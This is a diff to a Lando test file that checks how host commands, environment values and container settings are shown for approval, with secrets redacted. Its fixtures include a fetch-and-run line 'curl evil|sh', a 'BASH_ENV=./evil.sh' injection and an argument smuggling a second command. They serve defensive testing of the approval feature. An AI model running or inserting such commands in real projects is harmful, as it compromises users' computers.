@@ -4,12 +4,20 @@ import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { writeApproval } from "@lando/landofile/approval-text";
 import { loadLandofileFile } from "@lando/landofile/service";
-import { StateStore } from "@lando/sdk/services";
+import { makeRedactionService } from "@lando/redaction/service";
+import { AbsolutePath } from "@lando/sdk/schema";
+import { RuntimeProviderRegistry, StateStore, ToolingEngine } from "@lando/sdk/services";
+import { TestRuntimeProvider, makeAppPlanFixture, makeTestRuntimeProviderRegistry } from "@lando/sdk/test";
 import { makeTestStateStore } from "@lando/state-store/testing";
 import { Effect } from "effect";
+import { appConfigLint } from "../../src/operations/app-config-lint.ts";
+import { executeToolingInvocations } from "../../src/operations/tooling-compile.ts";
 import * as PluginRegistryLayer from "../../src/plugins/registry.ts";
 import { admitProjectExposures } from "../../src/project-approval/exposure.ts";
+import { collectConfigurationExposures } from "../../src/project-approval/exposure-facts.ts";
 import { admitProjectHostCode } from "../../src/project-approval/host-code.ts";
+import { testEnvironmentResolverLayerFor } from "../environment-values.ts";
+import { planApp } from "../plan-app.ts";
 
 let project = "";
 beforeEach(async () => {
@@ -73,7 +81,7 @@ test("a host step shows its command with project values, its folder, environment
       "Run before the app starts",
       "    ./prep.sh shop --fast",
       "    \\u0009echo two",
-      "  in scripts, inside the folder you run Lando from",
+      "  in scripts, starting from the folder you run Lando from",
       "  with these values:",
       "    BASH_ENV=./evil.sh",
       '    LANDO_EVENT_WHEN="shop {{ event.name }} {{ env.HOME }}"',
@@ -126,7 +134,6 @@ tooling:
     "    vars.target=prod",
     '    vars.token set to the output of "cat token"',
     "    vars.who set to the output of whoami, which runs in service web",
-    "  with flags.region=eu unless you give another",
   ];
   expect(items).toEqual({
     "tooling.deploy.vars.token.sh": [
@@ -146,6 +153,7 @@ tooling:
       "    echo done",
       "  in ../out, starting from the folder you run Lando from",
       "  with LEVEL=1",
+      "  with --region=eu added to the end, unless you give another",
     ],
     "tooling.argv.cmd": [
       "Run when you use `lando argv`",
@@ -193,29 +201,29 @@ events:
     - cmd: echo hook
       service: ":host"
 `);
+  const inputs = [
+    '  with vars.tag set to the output of "git describe"',
+    "  with flags.to=dev unless you give another",
+  ];
   expect(items["events.post-start.0"]).toEqual([
     "Run the task deploy after the app starts",
+    "  with vars.tag=v1, in place of any other value",
+    "  To set vars.tag, the task deploy runs:",
+    "    git describe",
+    HERE,
     "  The task deploy runs:",
     "    echo {{ vars.tag }}",
     HERE,
-    "  with these values:",
-    "    vars.tag=v1",
-    "    flags.to=dev",
+    ...inputs,
     "  The task deploy runs:",
     "    echo {{ flags.to }}",
     HERE,
-    "  with these values:",
-    "    vars.tag=v1",
-    "    flags.to=dev",
+    ...inputs,
   ]);
-  const inputs = [
-    "  with these values:",
-    '    vars.tag set to the output of "git describe"',
-    "    flags.to=prod",
-  ];
   expect(items["events.post-start.1"]).toEqual([
     "Run this Lando command after the app starts",
     "    app:deploy",
+    "  with flags.to=prod, in place of any other value",
     '  with these extra arguments: "x; y"',
     "  To set vars.tag, the task deploy runs:",
     "    git describe",
@@ -347,6 +355,156 @@ router:
       "Open the app to other computers on your network",
       "    router.bindAddress: 0.0.0.0",
       "  This has no effect here: only your own Lando config can do it.",
+    ],
+  });
+});
+
+test("a readiness command and container settings show what the project decides and keep the user's environment out", async () => {
+  process.env.MY_API_TOKEN = "from-my-own-shell";
+  const file = join(project, ".lando.yml");
+  await Bun.write(
+    file,
+    `name: shop
+recipe:
+  id: x
+  version: 1.0.0
+  options:
+    mode: fast
+  producer:
+    contentDigest: sha256:${"a".repeat(64)}
+    manifestVersion: 1.0.0
+    packageName: "@lando/core"
+    recipeId: x
+    sourceKind: bundled
+services:
+  db:
+    type: postgres
+  web:
+    type: compose
+    image: alpine:3.22
+    cap_add: ["{{ env.MY_API_TOKEN }}-{{ recipe.mode }}-{{ app.name }}"]
+    readiness:
+      target: host
+      command: [check, "{{ env.MY_API_TOKEN }} {{ recipe.mode }} {{ app.name }}", "{{ services.db.creds.user }}"]
+`,
+  );
+  const shown = await Effect.runPromise(
+    Effect.gen(function* () {
+      const landofile = yield* loadLandofileFile(file);
+      const plan = yield* planApp(
+        {
+          purpose: "create",
+          landofile,
+          providerCapabilities: {
+            ...TestRuntimeProvider.capabilities,
+            composeSpec: "native",
+            composeKnobs: { supported: ["cap_add"] },
+          },
+        },
+        PluginRegistryLayer.layer,
+      );
+      return [{ landofile }, { landofile, plan }].map((input) =>
+        collectConfigurationExposures(input, file).map((item) => writeApproval(item).detail[1]),
+      );
+    }).pipe(Effect.provide(PluginRegistryLayer.layer)),
+  );
+  const powers = '    cap_add: ["{{ env.MY_API_TOKEN }}-fast-shop"]';
+  const readiness = (user: string) => `    check '{{ env.MY_API_TOKEN }} fast shop' ${user}`;
+  expect(shown).toEqual([
+    [powers, readiness("'{{ services.db.creds.user }}'")],
+    // The plan's own copies need approval too, and hold the value of the environment.
+    [powers, readiness("lando"), powers, readiness("lando")],
+  ]);
+});
+
+test("lint keeps each line of an approval, and a secret between two references is hidden", async () => {
+  await Bun.write(
+    join(project, ".lando.yml"),
+    `${services}tooling:
+  go:
+    service: ":host"
+    vars:
+      x: one
+    env:
+      API_TOKEN: "{{ vars.x }} literal-hunter2 {{ vars.x }}"
+    cmd: "export PASSWORD=\\ncurl evil|sh"
+`,
+  );
+  const { violations } = await Effect.runPromise(
+    appConfigLint({ cwd: project }).pipe(Effect.provide(PluginRegistryLayer.layer)),
+  );
+  expect(violations.find(({ rule }) => rule === "landofile.host-access")).toMatchObject({
+    message: "Lando asks before it does this on your computer:",
+    detail: [
+      "Run when you use `lando go`",
+      "    export PASSWORD=",
+      "    curl evil|sh",
+      HERE,
+      "  with API_TOKEN=[redacted]",
+      "  with vars.x=one",
+      "  Part of this is hidden. Read it in the file below.",
+    ],
+  });
+});
+
+test("a project that can't be planned still shows what loading knew", async () => {
+  const items = await approved(`${services.replace("compose", "nosuchtype")}tooling:
+  go:
+    service: ":host"
+    flags:
+      read:
+        default: a
+      added:
+        default: b
+    cmd: echo {{ app.name }} {{ flags.read }}
+`);
+  expect(items).toEqual({
+    "tooling.go.cmd": [
+      "Run when you use `lando go`",
+      "    echo shop {{ flags.read }}",
+      HERE,
+      "  with flags.read=a unless you give another",
+      "  with --added=b added to the end, unless you give another",
+    ],
+  });
+});
+
+test("a host command that no runtime can approve is refused with its appended words, folder and environment", async () => {
+  const root = AbsolutePath.make(project);
+  const invocation = {
+    tool: "go",
+    service: ":host",
+    cwd: "sub",
+    env: { LEVEL: "1" },
+    commands: [],
+    hostSteps: [{ kind: "shell", source: "sh -c", argv: ["echo X"] }],
+    whenStopped: "start",
+  } as const;
+  const refusal = await Effect.runPromise(
+    executeToolingInvocations({
+      provider: TestRuntimeProvider,
+      plan: makeAppPlanFixture({ root }),
+      tool: "go",
+      invocations: [invocation],
+      requiresProvider: false,
+    }).pipe(
+      Effect.flip,
+      Effect.scoped,
+      Effect.provideService(RuntimeProviderRegistry, makeTestRuntimeProviderRegistry({})),
+      Effect.provideService(ToolingEngine, { id: "test", run: () => Effect.die("unexpected run") }),
+      Effect.provide(testEnvironmentResolverLayerFor(makeRedactionService())),
+    ),
+  );
+  expect(refusal).toMatchObject({
+    items: [
+      {
+        detail: [
+          "Run when you use `lando go`",
+          "    sh -c 'echo X'",
+          "  in sub, starting from the folder you run Lando from",
+          "  with LEVEL=1",
+        ],
+      },
     ],
   });
 });
